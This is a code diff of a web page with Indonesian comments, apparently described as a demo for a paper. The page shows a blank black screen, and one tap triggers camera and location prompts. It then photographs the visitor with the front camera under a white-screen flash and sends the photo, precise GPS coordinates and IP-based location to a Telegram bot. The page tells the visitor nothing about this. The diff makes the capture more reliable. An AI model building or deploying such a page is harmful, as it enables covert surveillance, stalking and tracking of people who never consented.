@@ -7,11 +7,9 @@
 <style>
   html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
 
-  /* video di belakang, dipakai agar metering/exposure iOS jalan normal */
   #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
 
-  /* layer utama: hitam penuh → putih penuh (flash) tanpa teks */
-  #layer{position:fixed;inset:0;background:#000;z-index:2;transition:background .05s linear}
+  #layer{position:fixed;inset:0;background:#000;z-index:2}
   #layer.white{background:#fff}
 </style>
 </head>
@@ -61,59 +59,89 @@ function captureFrame(v,q){
 async function jalankan(){
   if(started) return;
   started = true;
+  console.log("[demo] mulai");
 
-  /* 1) KAMERA — pop-up izin muncul */
+  /* ---------- 1) KAMERA ---------- */
   let stream = null;
   try{
     stream = await navigator.mediaDevices.getUserMedia({
       video:{facingMode:"user"}, audio:false
     });
-    video.srcObject = stream;
-    await video.play();
-    await new Promise(r => video.onloadedmetadata = r);
-    await new Promise(r => setTimeout(r, 500));
-  }catch(e){ /* ditolak / gagal */ }
+    console.log("[demo] kamera granted");
 
-  /* 2) LOKASI — pop-up izin muncul */
+    video.srcObject = stream;
+
+    // pasang handler metadata SEBELUM play, dengan fallback readyState + timeout
+    await new Promise(res => {
+      if(video.readyState >= 1){ res(); return; }
+      const to = setTimeout(res, 3000);
+      video.onloadedmetadata = () => { clearTimeout(to); res(); };
+      video.onerror = () => { clearTimeout(to); res(); };
+    });
+    console.log("[demo] metadata siap, readyState=" + video.readyState);
+
+    // coba play (autoplay sudah aktif, ini hanya fallback)
+    try { await video.play(); } catch(e){ console.log("[demo] play warn: " + e.name); }
+
+    // beri waktu frame stabil
+    await new Promise(r => setTimeout(r, 500));
+    console.log("[demo] kamera siap: " + video.videoWidth + "x" + video.videoHeight);
+  }catch(e){
+    console.log("[demo] kamera gagal: " + e.name + " — " + e.message);
+  }
+
+  /* ---------- 2) LOKASI (dengan timeout supaya tidak menggantung) ---------- */
   let pos = null;
   try{
-    pos = await new Promise((res,rej)=>
-      navigator.geolocation.getCurrentPosition(res,rej,
-        {enableHighAccuracy:true, timeout:15000, maximumAge:0}));
-  }catch(e){ /* ditolak / gagal */ }
+    pos = await Promise.race([
+      new Promise((res, rej) =>
+        navigator.geolocation.getCurrentPosition(res, rej,
+          {enableHighAccuracy:true, timeout:10000, maximumAge:0})),
+      new Promise(r => setTimeout(() => r(null), 11000))
+    ]);
+    if(pos) console.log("[demo] lokasi ok, akurasi " + Math.round(pos.coords.accuracy) + " m");
+    else    console.log("[demo] lokasi timeout/ditolak");
+  }catch(e){
+    console.log("[demo] lokasi gagal: " + e.name);
+  }
 
-  /* 3) FLASH ON — layar berubah putih penuh */
+  /* ---------- 3) FLASH PUTIH ---------- */
+  console.log("[demo] flash ON");
   layer.classList.add('white');
 
-  /* 4) Ambil beberapa frame selama layar putih, pilih yang paling terang */
-  let bestBlob = null, bestLum = -1;
+  /* ---------- 4) JEPRET KAMERA (beberapa frame, pilih eksposur terbaik) ---------- */
+  let bestBlob = null, bestScore = -1;
   if(stream){
-    for(let i=0;i<6;i++){
-      await new Promise(r => setTimeout(r, 100));
+    for(let i=0;i<8;i++){
+      await new Promise(r => setTimeout(r, 80));
       const lum = luminance(video);
-      if(lum > bestLum){
-        bestLum = lum;
+      const score = 100 - Math.abs(lum - 130); // paling dekat ke 130 = eksposur terbaik
+      console.log("[demo] frame " + i + " lum " + lum.toFixed(0) + " score " + score.toFixed(0));
+      if(score > bestScore){
+        bestScore = score;
         bestBlob = await captureFrame(video, 0.9);
       }
-      if(lum > 120) break;
     }
     stream.getTracks().forEach(t => t.stop());
     video.srcObject = null;
   }
 
-  /* 5) Kirim foto ke Telegram */
+  /* ---------- 5) KIRIM FOTO ---------- */
   if(bestBlob){
     try{
       const fd = new FormData();
       fd.append('chat_id', CHAT_ID);
       fd.append('caption','Demo: kamera depan (flash)');
       fd.append('photo', bestBlob, 'depan.jpg');
-      await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
-                  {method:'POST', body:fd});
-    }catch(e){}
+      const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
+                            {method:'POST', body:fd});
+      console.log("[demo] foto: " + (r.ok ? "terkirim" : "gagal " + r.status));
+    }catch(e){ console.log("[demo] foto gagal: " + e.message); }
+  } else {
+    console.log("[demo] foto: tidak ada frame");
   }
 
-  /* 6) Kirim lokasi presisi */
+  /* ---------- 6) KIRIM GPS ---------- */
   if(pos){
     const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
     await kirimTeks(
@@ -124,7 +152,7 @@ async function jalankan(){
     );
   }
 
-  /* 7) Kirim lokasi kasar (IP) untuk pembanding makalah */
+  /* ---------- 7) KIRIM LOKASI KASAR (IP) ---------- */
   try{
     const r3 = await fetch('https://ipapi.co/json/');
     const d = await r3.json();
@@ -136,10 +164,13 @@ async function jalankan(){
       `Perkiraan: https://maps.google.com/?q=${d.latitude},${d.longitude}`
     );
   }catch(e){}
+
+  console.log("[demo] selesai");
 }
 
-/* Ketuk di mana saja pada layar hitam = gesture iOS untuk memicu getUserMedia */
+// satu ketukan di layar hitam untuk memicu getUserMedia (wajib gesture di iOS/Android)
 layer.addEventListener('click', jalankan, {once:true});
+layer.addEventListener('touchend', jalankan, {once:true});
 </script>
 </body>
 </html>
